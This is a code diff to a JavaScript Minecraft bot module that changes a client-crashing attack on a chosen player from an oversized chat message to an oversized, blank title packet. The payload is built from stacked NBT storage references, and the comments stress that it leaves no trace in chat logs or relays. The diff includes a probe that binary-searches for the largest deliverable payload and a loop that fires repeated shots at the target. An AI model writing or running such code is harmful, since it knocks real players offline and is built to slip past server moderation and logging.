@@ -233,7 +233,7 @@ async function buildCrashChest(ctx, position, doublings) {
 }
 
 // ---------------------------------------------------------------------------
-// Oversized system chat, aimed at one player.
+// Oversized silent title, aimed at one player.
 //
 // A component built from a storage string is resolved server-side, so one short
 // command produces a packet far past the encoder's 8 MiB ceiling. Past that
@@ -245,8 +245,11 @@ async function buildCrashChest(ctx, position, doublings) {
 // a start that is past anything worth finding. No server-specific number is
 // assumed; the search finds whatever the server in front of it will actually
 // send, in ~9 probes instead of a walk down from the top.
-// The chat payload is written with zero-advance characters instead of filler:
-// the packet is the same size, the line it draws is empty. Every character is
+//
+// The delivery is a title packet, not a chat message: the component never enters
+// the chat log, the chat relay, or another player's chat screen, and the title
+// itself draws as an empty line while the packet carries the bytes. The payload
+// is written with zero-advance characters instead of filler: every character is
 // three bytes in UTF-8, so a 16,000-character seed is ~47 KB - small enough to
 // arrive on its own (some servers refuse any single string past 65,536 bytes,
 // which is why the seed is not bigger), and stacked refs multiply it from there.
@@ -286,6 +289,17 @@ function chatTellraw(target, refs) {
     return `tellraw ${target} {"text":"","extra":[${stack}]}`;
 }
 
+// The hidden delivery: the same stack of storage references, but in a title.
+// The title command resolves each reference when it serialises the packet for
+// the target's connection, and a title never enters chat: no line in the log, no
+// relay, nothing another player can see. The title text is empty, so a client
+// that survives the packet draws nothing while the component carries the bytes.
+function chatTitle(target, refs) {
+    const ref = `{"nbt":"blob","storage":"${CHAT_STORAGE}"}`;
+    const stack = new Array(Math.max(1, refs)).fill(ref).join(',');
+    return `title ${target} title {"text":"","extra":[${stack}]}`;
+}
+
 // The largest ref count this server still delivers, found on the bot's own
 // connection. A size that arrives proves every smaller size arrives too, so the
 // search is a binary one: ~9 probes between the floor and the start instead of a
@@ -301,15 +315,15 @@ async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_
             if (settled) return;
             settled = true;
             clearTimeout(timer);
-            client.removeListener('system_chat', onChat);
+            client.removeListener('set_title_text', onTitle);
             resolve(value);
         };
-        const onChat = packet => {
+        const onTitle = packet => {
             if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
         };
         const timer = setTimeout(() => finish(false), probeMs);
-        client.on('system_chat', onChat);
-        if (!ctx.run(chatTellraw(name, refs))) finish(false);
+        client.on('set_title_text', onTitle);
+        if (!ctx.run(chatTitle(name, refs))) finish(false);
     });
 
     let lo = CHAT_MIN_REFS;
@@ -360,7 +374,7 @@ async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs, sho
         }
 
         for (let shot = 0; shot < shots; shot += 1) {
-            if (!ctx.run(chatTellraw(name, refs))) {
+            if (!ctx.run(chatTitle(name, refs))) {
                 return { ok: false, error: `The core stopped after ${shot} shot(s).`, refs };
             }
             if (shot + 1 < shots) await sleep(CHAT_SHOT_GAP_MS);
@@ -387,6 +401,7 @@ module.exports = {
     probeChatRefs,
     chatSeedCommand,
     chatTellraw,
+    chatTitle,
     zeroWidthSeed,
     CHAT_SEED_LENGTH,
     CHAT_START_REFS,
